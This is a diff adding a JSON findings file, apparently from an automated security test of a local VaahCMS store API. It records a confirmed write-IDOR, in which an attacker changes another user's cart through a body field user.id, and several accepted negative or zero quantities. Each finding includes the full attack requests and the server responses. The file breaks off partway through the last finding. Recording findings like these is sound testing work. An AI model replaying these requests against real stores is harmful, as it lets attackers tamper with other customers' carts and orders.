@@ -1,0 +1,1268 @@
+[
+  {
+    "hypothesis_id": "write-idor-1",
+    "vuln_class": "write_idor",
+    "status": "confirmed",
+    "evidence": {
+      "owner_baseline": {
+        "status": 200,
+        "size": 3828,
+        "body": {
+          "success": true,
+          "data": {
+            "current_page": 1,
+            "data": [
+              {
+                "id": 2,
+                "uuid": "75e9b717-7a8a-4135-a8a6-d8d707f14653",
+                "vh_user_id": 3,
+                "vh_st_user_id": null,
+                "name": null,
+                "slug": null,
+                "is_active": null,
+                "meta": null,
+                "created_by": null,
+                "updated_by": null,
+                "deleted_by": null,
+                "created_at": "2026-12-03 03:22:38",
+                "updated_at": "2026-12-03 03:22:38",
+                "deleted_at": null,
+                "products_count": 1,
+                "cart_products_count": 9,
+                "user": {
+                  "id": 3,
+                  "uuid": "e25f5d4e-9ed8-46f4-8331-a06f8e42b01c",
+                  "email": "victim@example.com",
+                  "username": "victimtester",
+                  "display_name": null,
+                  "title": null,
+                  "designation": null,
+                  "first_name": "Victim",
+                  "middle_name": null,
+                  "last_name": "Tester",
+                  "gender": null,
+                  "country_calling_code": null,
+                  "phone": null,
+                  "bio": null,
+                  "website": null,
+                  "timezone": null,
+                  "alternate_email": null,
+                  "avatar_url": null,
+                  "birth": null,
+                  "country": null,
+                  "country_code": null,
+                  "mfa_methods": [],
+                  "last_login_at": "2026-12-03 03:39:50",
+                  "last_login_ip": null,
+                  "is_active": 1,
+                  "activated_at": null,
+                  "status": null,
+                  "security_code": null,
+                  "security_code_expired_at": null,
+                  "affiliate_code": null,
+                  "affiliate_code_used_at": null,
+                  "reset_password_code_sent_at": null,
+                  "reset_password_code_used_at": null,
+                  "registration_id": null,
+                  "foreign_user_id": null,
+                  "meta": {
+                    "custom_fields": []
+                  },
+                  "created_ip": "192.168.65.1",
+                  "created_by": 1,
+                  "updated_by": 3,
+                  "deleted_by": null,
+                  "created_at": "2026-12-03 03:22:15",
+                  "updated_at": "2026-12-03 03:39:50",
+                  "deleted_at": null,
+                  "avatar": "https://www.gravatar.com/avatar/5b0cb5d1c411fa2ee2ebbc1a08602bc5.jpg?s=80&d=mp&r=g",
+                  "name": "Victim Tester"
+                },
+                "products": [
+                  {
+                    "id": 2,
+                    "uuid": "40a6d47e-ed3a-11f1-ba01-aa0243daf52f",
+                    "taxonomy_id_product_type": 4,
+                    "vh_st_store_id": 1,
+                    "vh_st_brand_id": null,
+                    "vh_cms_content_form_field_id": null,
+                    "taxonomy_id_product_status": null,
+                    "name": "Gadget Beta",
+                    "slug": "gadget-beta",
+                    "summary": null,
+                    "details": null,
+                    "quantity": 50,
+                    "in_stock": 1,
+                    "available_at": null,
+                    "launch_at": null,
+                    "is_featured_on_home_page": null,
+                    "is_featured_on_category_page": null,
+                    "is_active": 1,
+                    "is_default": 0,
+                    "status_notes": null,
+                    "meta": null,
+                    "seo_title": null,
+                    "seo_meta_description": null,
+                    "seo_meta_keyword": null,
+                    "created_by": null,
+                    "updated_by": null,
+                    "deleted_by": null,
+                    "created_at": "2026-12-01 03:49:47",
+                    "updated_at": "2026-12-01 03:49:47",
+                    "deleted_at": null,
+                    "price": {
+                      "amount": "2999.00",
+                      "currency": {
+                        "code": "USD",
+                        "symbol": "$",
+                        "rate": 1
+                      }
+                    },
+                    "is_default_vendor_attached": false,
+                    "vendor_product_data": {
+                      "price_range": [
+                        "2999.00"
+                      ],
+                      "quantity": "100",
+                      "selected_vendor": {
+                        "id": 1,
+                        "uuid": "40a53c4a-ed3a-11f1-ba01-aa0243daf52f",
+                        "vh_st_store_id": null,
+                        "name": "Default Vendor",
+                        "slug": "default-vendor",
+                        "country_code": null,
+                        "phone_number": null,
+                        "email": null,
+                        "address": null,
+                        "taxonomy_id_vendor_business_type": null,
+                        "business_document_type": null,
+                        "business_document_detail": null,
+                        "business_document_file": null,
+                        "years_in_business": null,
+                        "services_offered": null,
+                        "owned_by": null,
+                        "registered_at": null,
+                        "auto_approve_products": null,
+                        "approved_by": null,
+                        "approved_at": null,
+                        "is_default": 1,
+                        "is_active": 1,
+                        "taxonomy_id_vendor_status": null,
+                        "status_notes": null,
+                        "meta": null,
+                        "created_by": null,
+                        "updated_by": null,
+                        "deleted_by": null,
+                        "created_at": "2026-12-01 03:49:47",
+                        "updated_at": "2026-12-01 03:49:47",
+                        "deleted_at": null
+                      },
+                      "price_source": "product_price"
+                    },
+                    "media": [],
+                    "grouped_attributes": [],
+                    "wishlist_ids": [],
+                    "pivot": {
+                      "vh_st_cart_id": 2,
+                      "vh_st_product_id": 2,
+                      "vh_st_product_variation_id": 2,
+                      "quantity": 9,
+                      "vh_st_vendor_id": 1,
+                      "id": 52,
+                      "created_at": "2026-12-03T03:22:38.000000Z",
+                      "updated_at": "2026-12-03T03:26:57.000000Z"
+                    }
+                  }
+                ]
+              }
+            ],
+            "first_page_url": "http://localhost:9039/api/store/carts?page=1",
+            "from": 1,
+            "last_page": 1,
+            "last_page_url": "http://localhost:9039/api/store/carts?page=1",
+            "links": [
+              {
+                "url": null,
+                "label": "&laquo; Previous",
+                "active": false
+              },
+              {
+                "url": "http://localhost:9039/api/store/carts?page=1",
+                "label": "1",
+                "active": true
+              },
+              {
+                "url": null,
+                "label": "Next &raquo;",
+                "active": false
+              }
+            ],
+            "next_page_url": null,
+            "path": "http://localhost:9039/api/store/carts",
+            "per_page": 20,
+            "prev_page_url": null,
+            "to": 1,
+            "total": 1
+          }
+        }
+      },
+      "attacker_write_request": {
+        "method": "POST",
+        "url": "http://localhost:9039/api/store/carts/generate",
+        "identity": "attacker",
+        "body": {
+          "user": {
+            "id": 3
+          },
+          "products": [
+            {
+              "id": 2,
+              "variation_id": 2,
+              "vendor_id": 1,
+              "quantity": 2
+            }
+          ]
+        }
+      },
+      "attacker_write_response": {
+        "status": 200,
+        "size": 384,
+        "body": {
+          "success": true,
+          "messages": [
+            "vaahcms-general.saved_successfully"
+          ],
+          "data": {
+            "id": 2,
+            "uuid": "75e9b717-7a8a-4135-a8a6-d8d707f14653",
+            "vh_user_id": 3,
+            "vh_st_user_id": null,
+            "name": null,
+            "slug": null,
+            "is_active": null,
+            "meta": null,
+            "created_by": null,
+            "updated_by": null,
+            "deleted_by": null,
+            "created_at": "2026-12-03 03:22:38",
+            "updated_at": "2026-12-03 03:22:38",
+            "deleted_at": null,
+            "cart_products_count": 11
+          }
+        }
+      },
+      "owner_readback_response": {
+        "status": 200,
+        "size": 3830,
+        "body": {
+          "success": true,
+          "data": {
+            "current_page": 1,
+            "data": [
+              {
+                "id": 2,
+                "uuid": "75e9b717-7a8a-4135-a8a6-d8d707f14653",
+                "vh_user_id": 3,
+                "vh_st_user_id": null,
+                "name": null,
+                "slug": null,
+                "is_active": null,
+                "meta": null,
+                "created_by": null,
+                "updated_by": null,
+                "deleted_by": null,
+                "created_at": "2026-12-03 03:22:38",
+                "updated_at": "2026-12-03 03:22:38",
+                "deleted_at": null,
+                "products_count": 1,
+                "cart_products_count": 11,
+                "user": {
+                  "id": 3,
+                  "uuid": "e25f5d4e-9ed8-46f4-8331-a06f8e42b01c",
+                  "email": "victim@example.com",
+                  "username": "victimtester",
+                  "display_name": null,
+                  "title": null,
+                  "designation": null,
+                  "first_name": "Victim",
+                  "middle_name": null,
+                  "last_name": "Tester",
+                  "gender": null,
+                  "country_calling_code": null,
+                  "phone": null,
+                  "bio": null,
+                  "website": null,
+                  "timezone": null,
+                  "alternate_email": null,
+                  "avatar_url": null,
+                  "birth": null,
+                  "country": null,
+                  "country_code": null,
+                  "mfa_methods": [],
+                  "last_login_at": "2026-12-03 03:39:50",
+                  "last_login_ip": null,
+                  "is_active": 1,
+                  "activated_at": null,
+                  "status": null,
+                  "security_code": null,
+                  "security_code_expired_at": null,
+                  "affiliate_code": null,
+                  "affiliate_code_used_at": null,
+                  "reset_password_code_sent_at": null,
+                  "reset_password_code_used_at": null,
+                  "registration_id": null,
+                  "foreign_user_id": null,
+                  "meta": {
+                    "custom_fields": []
+                  },
+                  "created_ip": "192.168.65.1",
+                  "created_by": 1,
+                  "updated_by": 3,
+                  "deleted_by": null,
+                  "created_at": "2026-12-03 03:22:15",
+                  "updated_at": "2026-12-03 03:39:50",
+                  "deleted_at": null,
+                  "avatar": "https://www.gravatar.com/avatar/5b0cb5d1c411fa2ee2ebbc1a08602bc5.jpg?s=80&d=mp&r=g",
+                  "name": "Victim Tester"
+                },
+                "products": [
+                  {
+                    "id": 2,
+                    "uuid": "40a6d47e-ed3a-11f1-ba01-aa0243daf52f",
+                    "taxonomy_id_product_type": 4,
+                    "vh_st_store_id": 1,
+                    "vh_st_brand_id": null,
+                    "vh_cms_content_form_field_id": null,
+                    "taxonomy_id_product_status": null,
+                    "name": "Gadget Beta",
+                    "slug": "gadget-beta",
+                    "summary": null,
+                    "details": null,
+                    "quantity": 50,
+                    "in_stock": 1,
+                    "available_at": null,
+                    "launch_at": null,
+                    "is_featured_on_home_page": null,
+                    "is_featured_on_category_page": null,
+                    "is_active": 1,
+                    "is_default": 0,
+                    "status_notes": null,
+                    "meta": null,
+                    "seo_title": null,
+                    "seo_meta_description": null,
+                    "seo_meta_keyword": null,
+                    "created_by": null,
+                    "updated_by": null,
+                    "deleted_by": null,
+                    "created_at": "2026-12-01 03:49:47",
+                    "updated_at": "2026-12-01 03:49:47",
+                    "deleted_at": null,
+                    "price": {
+                      "amount": "2999.00",
+                      "currency": {
+                        "code": "USD",
+                        "symbol": "$",
+                        "rate": 1
+                      }
+                    },
+                    "is_default_vendor_attached": false,
+                    "vendor_product_data": {
+                      "price_range": [
+                        "2999.00"
+                      ],
+                      "quantity": "100",
+                      "selected_vendor": {
+                        "id": 1,
+                        "uuid": "40a53c4a-ed3a-11f1-ba01-aa0243daf52f",
+                        "vh_st_store_id": null,
+                        "name": "Default Vendor",
+                        "slug": "default-vendor",
+                        "country_code": null,
+                        "phone_number": null,
+                        "email": null,
+                        "address": null,
+                        "taxonomy_id_vendor_business_type": null,
+                        "business_document_type": null,
+                        "business_document_detail": null,
+                        "business_document_file": null,
+                        "years_in_business": null,
+                        "services_offered": null,
+                        "owned_by": null,
+                        "registered_at": null,
+                        "auto_approve_products": null,
+                        "approved_by": null,
+                        "approved_at": null,
+                        "is_default": 1,
+                        "is_active": 1,
+                        "taxonomy_id_vendor_status": null,
+                        "status_notes": null,
+                        "meta": null,
+                        "created_by": null,
+                        "updated_by": null,
+                        "deleted_by": null,
+                        "created_at": "2026-12-01 03:49:47",
+                        "updated_at": "2026-12-01 03:49:47",
+                        "deleted_at": null
+                      },
+                      "price_source": "product_price"
+                    },
+                    "media": [],
+                    "grouped_attributes": [],
+                    "wishlist_ids": [],
+                    "pivot": {
+                      "vh_st_cart_id": 2,
+                      "vh_st_product_id": 2,
+                      "vh_st_product_variation_id": 2,
+                      "quantity": 11,
+                      "vh_st_vendor_id": 1,
+                      "id": 52,
+                      "created_at": "2026-12-03T03:22:38.000000Z",
+                      "updated_at": "2026-12-03T03:39:59.000000Z"
+                    }
+                  }
+                ]
+              }
+            ],
+            "first_page_url": "http://localhost:9039/api/store/carts?page=1",
+            "from": 1,
+            "last_page": 1,
+            "last_page_url": "http://localhost:9039/api/store/carts?page=1",
+            "links": [
+              {
+                "url": null,
+                "label": "&laquo; Previous",
+                "active": false
+              },
+              {
+                "url": "http://localhost:9039/api/store/carts?page=1",
+                "label": "1",
+                "active": true
+              },
+              {
+                "url": null,
+                "label": "Next &raquo;",
+                "active": false
+              }
+            ],
+            "next_page_url": null,
+            "path": "http://localhost:9039/api/store/carts",
+            "per_page": 20,
+            "prev_page_url": null,
+            "to": 1,
+            "total": 1
+          }
+        }
+      }
+    },
+    "repro_steps": [
+      "As victim: GET /api/store/carts -> 'data.data.0.products.0.pivot.quantity' = 9",
+      "As attacker: POST /api/store/carts/generate with body['user.id']=3 (not the attacker's own id) and 'products.0.quantity'=2",
+      "As victim: GET /api/store/carts -> 'data.data.0.products.0.pivot.quantity' = 11 = write-IDOR (attacker modified another user's object via a JSON body field)"
+    ],
+    "oracle": "write_idor",
+    "detail": "attacker (attacker) changed victim's 'data.data.0.products.0.pivot.quantity' 9 -> 11 (sent 2, added) at /api/store/carts/generate via body field 'user.id'=3",
+    "locus": {
+      "endpoint": "POST /api/store/carts/generate",
+      "param": "products.0.quantity",
+      "value": 2
+    }
+  },
+  {
+    "hypothesis_id": "logic-1",
+    "vuln_class": "logic_param",
+    "status": "confirmed",
+    "evidence": {
+      "mutating_request": {
+        "method": "POST",
+        "url": "http://localhost:9039/api/store/carts/generate",
+        "identity": "attacker",
+        "body": {
+          "user": {
+            "id": 1
+          },
+          "products": [
+            {
+              "id": 2,
+              "variation_id": 2,
+              "vendor_id": 1,
+              "quantity": -1
+            }
+          ]
+        }
+      },
+      "mutating_response": {
+        "status": 200,
+        "size": 384,
+        "body": {
+          "success": true,
+          "messages": [
+            "vaahcms-general.saved_successfully"
+          ],
+          "data": {
+            "id": 1,
+            "uuid": "7c9c4340-1054-4e6d-bac2-db2ceba043b0",
+            "vh_user_id": 1,
+            "vh_st_user_id": null,
+            "name": null,
+            "slug": null,
+            "is_active": null,
+            "meta": null,
+            "created_by": null,
+            "updated_by": null,
+            "deleted_by": null,
+            "created_at": "2026-12-01 16:52:42",
+            "updated_at": "2026-12-01 16:52:42",
+            "deleted_at": null,
+            "cart_products_count": -1
+          }
+        }
+      },
+      "final_response": {
+        "status": 200,
+        "size": 3830,
+        "body": {
+          "success": true,
+          "data": {
+            "current_page": 1,
+            "data": [
+              {
+                "id": 1,
+                "uuid": "7c9c4340-1054-4e6d-bac2-db2ceba043b0",
+                "vh_user_id": 1,
+                "vh_st_user_id": null,
+                "name": null,
+                "slug": null,
+                "is_active": null,
+                "meta": null,
+                "created_by": null,
+                "updated_by": null,
+                "deleted_by": null,
+                "created_at": "2026-12-01 16:52:42",
+                "updated_at": "2026-12-01 16:52:42",
+                "deleted_at": null,
+                "products_count": 1,
+                "cart_products_count": -1,
+                "user": {
+                  "id": 1,
+                  "uuid": "40a3b907-ed3a-11f1-ba01-aa0243daf52f",
+                  "email": "test@example.com",
+                  "username": "testuser",
+                  "display_name": null,
+                  "title": null,
+                  "designation": null,
+                  "first_name": "Test",
+                  "middle_name": null,
+                  "last_name": "User",
+                  "gender": null,
+                  "country_calling_code": null,
+                  "phone": null,
+                  "bio": null,
+                  "website": null,
+                  "timezone": null,
+                  "alternate_email": null,
+                  "avatar_url": null,
+                  "birth": null,
+                  "country": null,
+                  "country_code": null,
+                  "mfa_methods": [],
+                  "last_login_at": "2026-12-03 03:39:49",
+                  "last_login_ip": null,
+                  "is_active": 1,
+                  "activated_at": "2026-12-01 03:49:47",
+                  "status": "active",
+                  "security_code": null,
+                  "security_code_expired_at": null,
+                  "affiliate_code": null,
+                  "affiliate_code_used_at": null,
+                  "reset_password_code_sent_at": null,
+                  "reset_password_code_used_at": null,
+                  "registration_id": null,
+                  "foreign_user_id": null,
+                  "meta": {
+                    "custom_fields": []
+                  },
+                  "created_ip": null,
+                  "created_by": null,
+                  "updated_by": 1,
+                  "deleted_by": null,
+                  "created_at": "2026-12-01 03:49:47",
+                  "updated_at": "2026-12-03 03:39:49",
+                  "deleted_at": null,
+                  "avatar": "https://www.gravatar.com/avatar/55502f40dc8b7c769880b10874abc9d0.jpg?s=80&d=mp&r=g",
+                  "name": "Test User"
+                },
+                "products": [
+                  {
+                    "id": 2,
+                    "uuid": "40a6d47e-ed3a-11f1-ba01-aa0243daf52f",
+                    "taxonomy_id_product_type": 4,
+                    "vh_st_store_id": 1,
+                    "vh_st_brand_id": null,
+                    "vh_cms_content_form_field_id": null,
+                    "taxonomy_id_product_status": null,
+                    "name": "Gadget Beta",
+                    "slug": "gadget-beta",
+                    "summary": null,
+                    "details": null,
+                    "quantity": 50,
+                    "in_stock": 1,
+                    "available_at": null,
+                    "launch_at": null,
+                    "is_featured_on_home_page": null,
+                    "is_featured_on_category_page": null,
+                    "is_active": 1,
+                    "is_default": 0,
+                    "status_notes": null,
+                    "meta": null,
+                    "seo_title": null,
+                    "seo_meta_description": null,
+                    "seo_meta_keyword": null,
+                    "created_by": null,
+                    "updated_by": null,
+                    "deleted_by": null,
+                    "created_at": "2026-12-01 03:49:47",
+                    "updated_at": "2026-12-01 03:49:47",
+                    "deleted_at": null,
+                    "price": {
+                      "amount": "2999.00",
+                      "currency": {
+                        "code": "USD",
+                        "symbol": "$",
+                        "rate": 1
+                      }
+                    },
+                    "is_default_vendor_attached": false,
+                    "vendor_product_data": {
+                      "price_range": [
+                        "2999.00"
+                      ],
+                      "quantity": "100",
+                      "selected_vendor": {
+                        "id": 1,
+                        "uuid": "40a53c4a-ed3a-11f1-ba01-aa0243daf52f",
+                        "vh_st_store_id": null,
+                        "name": "Default Vendor",
+                        "slug": "default-vendor",
+                        "country_code": null,
+                        "phone_number": null,
+                        "email": null,
+                        "address": null,
+                        "taxonomy_id_vendor_business_type": null,
+                        "business_document_type": null,
+                        "business_document_detail": null,
+                        "business_document_file": null,
+                        "years_in_business": null,
+                        "services_offered": null,
+                        "owned_by": null,
+                        "registered_at": null,
+                        "auto_approve_products": null,
+                        "approved_by": null,
+                        "approved_at": null,
+                        "is_default": 1,
+                        "is_active": 1,
+                        "taxonomy_id_vendor_status": null,
+                        "status_notes": null,
+                        "meta": null,
+                        "created_by": null,
+                        "updated_by": null,
+                        "deleted_by": null,
+                        "created_at": "2026-12-01 03:49:47",
+                        "updated_at": "2026-12-01 03:49:47",
+                        "deleted_at": null
+                      },
+                      "price_source": "product_price"
+                    },
+                    "media": [],
+                    "grouped_attributes": [],
+                    "wishlist_ids": [],
+                    "pivot": {
+                      "vh_st_cart_id": 1,
+                      "vh_st_product_id": 2,
+                      "vh_st_product_variation_id": 2,
+                      "quantity": -1,
+                      "vh_st_vendor_id": 1,
+                      "id": 95,
+                      "created_at": "2026-12-03T03:40:00.000000Z",
+                      "updated_at": "2026-12-03T03:40:00.000000Z"
+                    }
+                  }
+                ]
+              }
+            ],
+            "first_page_url": "http://localhost:9039/api/store/carts?page=1",
+            "from": 1,
+            "last_page": 1,
+            "last_page_url": "http://localhost:9039/api/store/carts?page=1",
+            "links": [
+              {
+                "url": null,
+                "label": "&laquo; Previous",
+                "active": false
+              },
+              {
+                "url": "http://localhost:9039/api/store/carts?page=1",
+                "label": "1",
+                "active": true
+              },
+              {
+                "url": null,
+                "label": "Next &raquo;",
+                "active": false
+              }
+            ],
+            "next_page_url": null,
+            "path": "http://localhost:9039/api/store/carts",
+            "per_page": 20,
+            "prev_page_url": null,
+            "to": 1,
+            "total": 1
+          }
+        }
+      }
+    },
+    "repro_steps": [
+      "PUT /api/store/carts/1/update",
+      "POST /api/store/carts/generate",
+      "GET /api/store/carts"
+    ],
+    "oracle": "invariant",
+    "detail": "invariant 'products.0.quantity >= 1' broken: server accepted products.0.quantity=-1 and completed the flow",
+    "locus": {
+      "endpoint": "POST http://localhost:9039/api/store/carts/generate",
+      "param": "products.0.quantity",
+      "value": -1
+    }
+  },
+  {
+    "hypothesis_id": "logic-2",
+    "vuln_class": "logic_param",
+    "status": "confirmed",
+    "evidence": {
+      "mutating_request": {
+        "method": "POST",
+        "url": "http://localhost:9039/api/store/carts/generate",
+        "identity": "attacker",
+        "body": {
+          "user": {
+            "id": 1
+          },
+          "products": [
+            {
+              "id": 2,
+              "variation_id": 2,
+              "vendor_id": 1,
+              "quantity": 0
+            }
+          ]
+        }
+      },
+      "mutating_response": {
+        "status": 200,
+        "size": 383,
+        "body": {
+          "success": true,
+          "messages": [
+            "vaahcms-general.saved_successfully"
+          ],
+          "data": {
+            "id": 1,
+            "uuid": "7c9c4340-1054-4e6d-bac2-db2ceba043b0",
+            "vh_user_id": 1,
+            "vh_st_user_id": null,
+            "name": null,
+            "slug": null,
+            "is_active": null,
+            "meta": null,
+            "created_by": null,
+            "updated_by": null,
+            "deleted_by": null,
+            "created_at": "2026-12-01 16:52:42",
+            "updated_at": "2026-12-01 16:52:42",
+            "deleted_at": null,
+            "cart_products_count": 0
+          }
+        }
+      },
+      "final_response": {
+        "status": 200,
+        "size": 3828,
+        "body": {
+          "success": true,
+          "data": {
+            "current_page": 1,
+            "data": [
+              {
+                "id": 1,
+                "uuid": "7c9c4340-1054-4e6d-bac2-db2ceba043b0",
+                "vh_user_id": 1,
+                "vh_st_user_id": null,
+                "name": null,
+                "slug": null,
+                "is_active": null,
+                "meta": null,
+                "created_by": null,
+                "updated_by": null,
+                "deleted_by": null,
+                "created_at": "2026-12-01 16:52:42",
+                "updated_at": "2026-12-01 16:52:42",
+                "deleted_at": null,
+                "products_count": 1,
+                "cart_products_count": 0,
+                "user": {
+                  "id": 1,
+                  "uuid": "40a3b907-ed3a-11f1-ba01-aa0243daf52f",
+                  "email": "test@example.com",
+                  "username": "testuser",
+                  "display_name": null,
+                  "title": null,
+                  "designation": null,
+                  "first_name": "Test",
+                  "middle_name": null,
+                  "last_name": "User",
+                  "gender": null,
+                  "country_calling_code": null,
+                  "phone": null,
+                  "bio": null,
+                  "website": null,
+                  "timezone": null,
+                  "alternate_email": null,
+                  "avatar_url": null,
+                  "birth": null,
+                  "country": null,
+                  "country_code": null,
+                  "mfa_methods": [],
+                  "last_login_at": "2026-12-03 03:39:49",
+                  "last_login_ip": null,
+                  "is_active": 1,
+                  "activated_at": "2026-12-01 03:49:47",
+                  "status": "active",
+                  "security_code": null,
+                  "security_code_expired_at": null,
+                  "affiliate_code": null,
+                  "affiliate_code_used_at": null,
+                  "reset_password_code_sent_at": null,
+                  "reset_password_code_used_at": null,
+                  "registration_id": null,
+                  "foreign_user_id": null,
+                  "meta": {
+                    "custom_fields": []
+                  },
+                  "created_ip": null,
+                  "created_by": null,
+                  "updated_by": 1,
+                  "deleted_by": null,
+                  "created_at": "2026-12-01 03:49:47",
+                  "updated_at": "2026-12-03 03:39:49",
+                  "deleted_at": null,
+                  "avatar": "https://www.gravatar.com/avatar/55502f40dc8b7c769880b10874abc9d0.jpg?s=80&d=mp&r=g",
+                  "name": "Test User"
+                },
+                "products": [
+                  {
+                    "id": 2,
+                    "uuid": "40a6d47e-ed3a-11f1-ba01-aa0243daf52f",
+                    "taxonomy_id_product_type": 4,
+                    "vh_st_store_id": 1,
+                    "vh_st_brand_id": null,
+                    "vh_cms_content_form_field_id": null,
+                    "taxonomy_id_product_status": null,
+                    "name": "Gadget Beta",
+                    "slug": "gadget-beta",
+                    "summary": null,
+                    "details": null,
+                    "quantity": 50,
+                    "in_stock": 1,
+                    "available_at": null,
+                    "launch_at": null,
+                    "is_featured_on_home_page": null,
+                    "is_featured_on_category_page": null,
+                    "is_active": 1,
+                    "is_default": 0,
+                    "status_notes": null,
+                    "meta": null,
+                    "seo_title": null,
+                    "seo_meta_description": null,
+                    "seo_meta_keyword": null,
+                    "created_by": null,
+                    "updated_by": null,
+                    "deleted_by": null,
+                    "created_at": "2026-12-01 03:49:47",
+                    "updated_at": "2026-12-01 03:49:47",
+                    "deleted_at": null,
+                    "price": {
+                      "amount": "2999.00",
+                      "currency": {
+                        "code": "USD",
+                        "symbol": "$",
+                        "rate": 1
+                      }
+                    },
+                    "is_default_vendor_attached": false,
+                    "vendor_product_data": {
+                      "price_range": [
+                        "2999.00"
+                      ],
+                      "quantity": "100",
+                      "selected_vendor": {
+                        "id": 1,
+                        "uuid": "40a53c4a-ed3a-11f1-ba01-aa0243daf52f",
+                        "vh_st_store_id": null,
+                        "name": "Default Vendor",
+                        "slug": "default-vendor",
+                        "country_code": null,
+                        "phone_number": null,
+                        "email": null,
+                        "address": null,
+                        "taxonomy_id_vendor_business_type": null,
+                        "business_document_type": null,
+                        "business_document_detail": null,
+                        "business_document_file": null,
+                        "years_in_business": null,
+                        "services_offered": null,
+                        "owned_by": null,
+                        "registered_at": null,
+                        "auto_approve_products": null,
+                        "approved_by": null,
+                        "approved_at": null,
+                        "is_default": 1,
+                        "is_active": 1,
+                        "taxonomy_id_vendor_status": null,
+                        "status_notes": null,
+                        "meta": null,
+                        "created_by": null,
+                        "updated_by": null,
+                        "deleted_by": null,
+                        "created_at": "2026-12-01 03:49:47",
+                        "updated_at": "2026-12-01 03:49:47",
+                        "deleted_at": null
+                      },
+                      "price_source": "product_price"
+                    },
+                    "media": [],
+                    "grouped_attributes": [],
+                    "wishlist_ids": [],
+                    "pivot": {
+                      "vh_st_cart_id": 1,
+                      "vh_st_product_id": 2,
+                      "vh_st_product_variation_id": 2,
+                      "quantity": 0,
+                      "vh_st_vendor_id": 1,
+                      "id": 96,
+                      "created_at": "2026-12-03T03:40:00.000000Z",
+                      "updated_at": "2026-12-03T03:40:00.000000Z"
+                    }
+                  }
+                ]
+              }
+            ],
+            "first_page_url": "http://localhost:9039/api/store/carts?page=1",
+            "from": 1,
+            "last_page": 1,
+            "last_page_url": "http://localhost:9039/api/store/carts?page=1",
+            "links": [
+              {
+                "url": null,
+                "label": "&laquo; Previous",
+                "active": false
+              },
+              {
+                "url": "http://localhost:9039/api/store/carts?page=1",
+                "label": "1",
+                "active": true
+              },
+              {
+                "url": null,
+                "label": "Next &raquo;",
+                "active": false
+              }
+            ],
+            "next_page_url": null,
+            "path": "http://localhost:9039/api/store/carts",
+            "per_page": 20,
+            "prev_page_url": null,
+            "to": 1,
+            "total": 1
+          }
+        }
+      }
+    },
+    "repro_steps": [
+      "PUT /api/store/carts/1/update",
+      "POST /api/store/carts/generate",
+      "GET /api/store/carts"
+    ],
+    "oracle": "invariant",
+    "detail": "invariant 'products.0.quantity >= 1' broken: server accepted products.0.quantity=0 and completed the flow",
+    "locus": {
+      "endpoint": "POST http://localhost:9039/api/store/carts/generate",
+      "param": "products.0.quantity",
+      "value": 0
+    }
+  },
+  {
+    "hypothesis_id": "logic-3",
+    "vuln_class": "logic_param",
+    "status": "confirmed",
+    "evidence": {
+      "mutating_request": {
+        "method": "POST",
+        "url": "http://localhost:9039/api/store/carts/generate",
+        "identity": "attacker",
+        "body": {
+          "user": {
+            "id": 1
+          },
+          "products": [
+            {
+              "id": 2,
+              "variation_id": 2,
+              "vendor_id": 1,
+              "quantity": -100
+            }
+          ]
+        }
+      },
+      "mutating_response": {
+        "status": 200,
+        "size": 386,
+        "body": {
+          "success": true,
+          "messages": [
+            "vaahcms-general.saved_successfully"
+          ],
+          "data": {
+            "id": 1,
+            "uuid": "7c9c4340-1054-4e6d-bac2-db2ceba043b0",
+            "vh_user_id": 1,
+            "vh_st_user_id": null,
+            "name": null,
+            "slug": null,
+            "is_active": null,
+            "meta": null,
+            "created_by": null,
+            "updated_by": null,
+            "deleted_by": null,
+            "created_at": "2026-12-01 16:52:42",
+            "updated_at": "2026-12-01 16:52:42",
+            "deleted_at": null,
+            "cart_products_count": -100
+          }
+        }
+      },
+      "final_response": {
+        "status": 200,
+        "size": 3834,
+        "body": {
+          "success": true,
+          "data": {
+            "current_page": 1,
+            "data": [
+              {
+                "id": 1,
+                "uuid": "7c9c4340-1054-4e6d-bac2-db2ceba043b0",
+                "vh_user_id": 1,
+                "vh_st_user_id": null,
+                "name": null,
+                "slug": null,
+                "is_active": null,
+                "meta": null,
+                "created_by": null,
+                "updated_by": null,
+                "deleted_by": null,
+                "created_at": "2026-12-01 16:52:42",
+                "updated_at": "2026-12-01 16:52:42",
+                "deleted_at": null,
+                "products_count": 1,
+                "cart_products_count": -100,
+                "user": {
+                  "id": 1,
+                  "uuid": "40a3b907-ed3a-11f1-ba01-aa0243daf52f",
+                  "email": "test@example.com",
+                  "username": "testuser",
+                  "display_name": null,
+                  "title": null,
+                  "designation": null,
+                  "first_name": "Test",
+                  "middle_name": null,
+                  "last_name": "User",
+                  "gender": null,
+                  "country_calling_code": null,
+                  "phone": null,
+                  "bio": null,
+                  "website": null,
+                  "timezone": null,
+                  "alternate_email": null,
+                  "avatar_url": null,
+                  "birth": null,
+                  "country": null,
+                  "country_code": null,
+                  "mfa_methods": [],
+                  "last_login_at": "2026-12-03 03:39:49",
+                  "last_login_ip": null,
+                  "is_active": 1,
+                  "activated_at": "2026-12-01 03:49:47",
+                  "status": "active",
+                  "security_code": null,
+                  "security_code_expired_at": null,
+                  "affiliate_code": null,
+                  "affiliate_code_used_at": null,
+                  "reset_password_code_sent_at": null,
+                  "reset_password_code_used_at": null,
+                  "registration_id": null,
+                  "foreign_user_id": null,
+                  "meta": {
+                    "custom_fields": []
+                  },
+                  "created_ip": null,
+                  "created_by": null,
+                  "updated_by": 1,
+                  "deleted_by": null,
+                  "created_at": "2026-12-01 03:49:47",
+                  "updated_at": "2026-12-03 03:39:49",
+                  "deleted_at": null,
+                  "avatar": "https://www.gravatar.com/avatar/55502f40dc8b7c769880b10874abc9d0.jpg?s=80&d=mp&r=g",
+                  "name": "Test User"
+                },
+                "products": [
+                  {
+                    "id": 2,
+                    "uuid": "40a6d47e-ed3a-11f1-ba01-aa0243daf52f",
+                    "taxonomy_id_product_type": 4,
+                    "vh_st_store_id": 1,
+                    "vh_st_brand_id": null,
+                    "vh_cms_content_form_field_id": null,
+                    "taxonomy_id_product_status": null,
+                    "name": "Gadget Beta",
+                    "slug": "gadget-beta",
+                    "summary": null,
+                    "details": null,
+                    "quantity": 50,
+                    "in_stock": 1,
+                    "available_at": null,
+                    "launch_at": null,
+                    "is_featured_on_home_page": null,
+                    "is_featured_on_category_page": null,
+                    "is_active": 1,
+                    "is_default": 0,
+                    "status_notes": null,
+                    "meta": null,
+                    "seo_title": null,
+                    "seo_meta_description": null,
+                    "seo_meta_keyword": null,
+                    "created_by": null,
+                    "updated_by": null,
+                    "deleted_by": null,
+                    "created_at": "2026-12-01 03:49:47",
+                    "updated_at": "2026-12-01 03:49:47",
+                    "deleted_at": null,
+                    "price": {
+                      "amount": "2999.00",
+                      "currency": {
+                        "code": "USD",
